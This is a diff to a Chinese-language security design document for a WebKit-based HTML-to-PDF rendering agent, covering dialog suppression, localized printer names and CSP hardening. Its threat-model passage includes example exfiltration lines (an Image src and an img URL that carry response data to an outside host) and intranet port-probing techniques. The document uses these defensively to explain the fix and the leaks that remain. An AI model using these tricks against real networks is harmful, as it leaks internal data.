@@ -48,7 +48,7 @@
 3. **页面脚本可能弹出界面。** 不可见窗口里的 `alert()`、`window.print()` 默认仍会弹出 GTK 对话框；通过 `script-dialog`、`print`、`permission-request`、`run-file-chooser` 信号全部吞掉或拒绝。这些拦截在加载文档之前装好（窗口先加载 `about:blank`）。
 4. **死循环的网页进程。** 超时或请求被取消时，先结束该窗口的网页进程再销毁窗口；实测取消后网页进程、临时目录和内存里的文档都立即消失。
 
-5. **文件打印机的名字随语言变化。** 不弹对话框打印时，WebKit 按 `PrintSettings` 里的打印机名在 GTK 的打印机列表里找打印机，找不到就报 “Printer not found”。GTK 的文件打印机是用 `gtk30` 翻译域里的 `_("Print to File")` 命名的：英文环境叫 `Print to File`，中文桌面上叫“打印到文件”。最初写死英文名，在中文桌面上 HTML 渲染会全部失败。
+5. **文件打印机的名字随语言变化。** 不弹对话框打印时，WebKit 按 `PrintSettings` 里的打印机名在 GTK 的打印机列表里找打印机，找不到就报 “Printer not found”。GTK 的文件打印机是用 `gtk30` 翻译域里的 `_("Print to File")` 命名的：英文环境叫 `Print to File`，中文桌面上叫“打印到文件”。最初写死英文名，按这个机制推断，在中文桌面上 HTML 渲染会因为找不到打印机而失败（这一点是推断，没有实际复现过）。
    现在用 `glib::dgettext("gtk30", "Print to File")` 取名字，和 GTK 自己的查找完全一样；没有译文时得到的就是英文原名。没有找到不经过显示名选择文件打印机的办法：WebKit 不弹对话框打印时只认打印机名。验证：CI 的 Ubuntu 任务装上 `language-pack-gnome-zh-hans`，在 `LANG=zh_CN.UTF-8` 下启动 Agent 渲染中文 HTML（`scripts/ci-e2e.sh`，脚本会先确认 `gtk30` 里确实有这条译文）。
 
 ## 安全措施汇总
@@ -69,7 +69,7 @@
 
 **能读到什么：** 从用户这台电脑能访问到、且**不需要登录**就能拿到的 http/https 图片和样式表的内容（以图像或排版结果的形式出现在 PDF 里），包括公司内网（例如 `http://10.x.x.x/…`、`http://intranet/…`）和本机服务（`http://127.0.0.1:端口/…`）。需要登录的资源拿不到：渲染窗口不带 Cookie、不用保存的密码，HTTP 认证会被取消。iframe 被禁止。Agent 自己的本地接口需要令牌，也读不到。
 
-**本轮修正前更严重：** 之前 CSP 是 `connect-src http: https:`，文档里的脚本可以直接发请求。实测（本机测试服务器，返回 `Access-Control-Allow-Origin: *`）：`fetch`、同步和异步 XHR、`sendBeacon`、`EventSource`、`<a ping>` 全部到达服务器，脚本还读到了 `fetch` 的响应正文，并通过 `new Image().src = "…?" + 正文` 转发出去。也就是说，内网或本机上返回宽松 CORS 头的接口，其响应可以被脚本读出并发往别处，根本不需要 PDF。改成 `connect-src 'none'` 后，同样的文档里这些请求服务器一个都没收到，只收到了 `<img>` 的请求，PDF 照常生成。剩下的就是上面说的图片、样式表、字体这一类子资源；注意子资源的地址本身也能带出数据（例如 `<img src="http://外部/?x=…">`），但脚本已经读不到任何响应内容，能带出的只有文档本来就有的东西。
+**本轮修正前更严重：** 之前 CSP 是 `connect-src http: https:`，文档里的脚本可以直接发请求。实测（本机测试服务器，返回 `Access-Control-Allow-Origin: *`）：`fetch`、同步和异步 XHR、`sendBeacon`、`EventSource`、`<a ping>` 全部到达服务器，脚本还读到了 `fetch` 的响应正文，并通过 `new Image().src = "…?" + 正文` 转发出去。也就是说，内网或本机上返回宽松 CORS 头的接口，其响应可以被脚本读出并发往别处，根本不需要 PDF。改成 `connect-src 'none'` 后，同样的文档里这些请求服务器一个都没收到，只收到了 `<img>` 的请求，PDF 照常生成。剩下的就是上面说的图片、样式表、字体这一类子资源；注意子资源的地址本身也能带出数据（例如 `<img src="http://外部/?x=…">`），脚本不能再用 `fetch`/XHR 读接口的响应，但仍然能通过子资源了解内网和本机的情况，并把结果放进子资源地址里带出去：从图片的 `onload`/`onerror`、尺寸和加载耗时判断某个地址和端口是否存在；对返回宽松 CORS 头的图片用 canvas 读出像素；加载内网上的 JSONP 脚本。WebSocket 和 Worker 里的请求按规范也受 `connect-src 'none'` 限制，但这两条没有实测。
 
 **以后可以怎么关掉（及代价）：**
 
